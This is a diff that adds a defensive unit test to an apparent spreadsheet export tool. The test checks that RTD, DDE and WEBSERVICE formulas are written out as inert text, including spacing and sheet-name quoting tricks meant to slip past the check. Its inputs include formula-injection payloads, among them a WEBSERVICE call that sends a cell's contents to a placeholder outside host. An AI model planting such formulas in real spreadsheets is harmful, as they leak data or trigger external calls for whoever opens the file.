@@ -207,6 +207,13 @@ describe('formulas Wabi can’t work out', () => {
 		expect(left.find((one) => one.what === 'texts')).toEqual({ what: 'texts', count: 2, where: 'A1, A3' });
 		expect(partOf(bytes, 'xl/worksheets/sheet1.xml')).not.toContain('<f>');
 	});
+	test('neither a space before the bracket nor the sign of a text in the name of a sheet hides one', () => {
+		const book = fresh(), wide = snapshot(book.data);
+		wide.sheets[0].name = 'My "big" plan';
+		const leaves = (input: string) => leavesAs({ id: 'v', cell: 'c', input, parents: [], cached: 1 }, wide, book.id, 'xlsx', false);
+		for (const input of ['=RTD ("x",,"y")', '=DDE  ("a","b","c")', "='My \"big\" plan'!A1&WEBSERVICE(\"https://example.invalid/\"&A1)", "='My \"big\" plan'!A1&WEBSERVICE (A1)&\"\"", '=_xlfn.WEBSERVICE\n(A1)']) expect([input, leaves(input)]).toEqual([input, 'text']);
+		expect(leaves("='My \"big\" plan'!A1+ACOS (1)")).toEqual({ formula: "'My \"big\" plan'!A1+ACOS (1)", ranges: false });
+	});
 });
 
 describe('the list of what stays behind', () => {
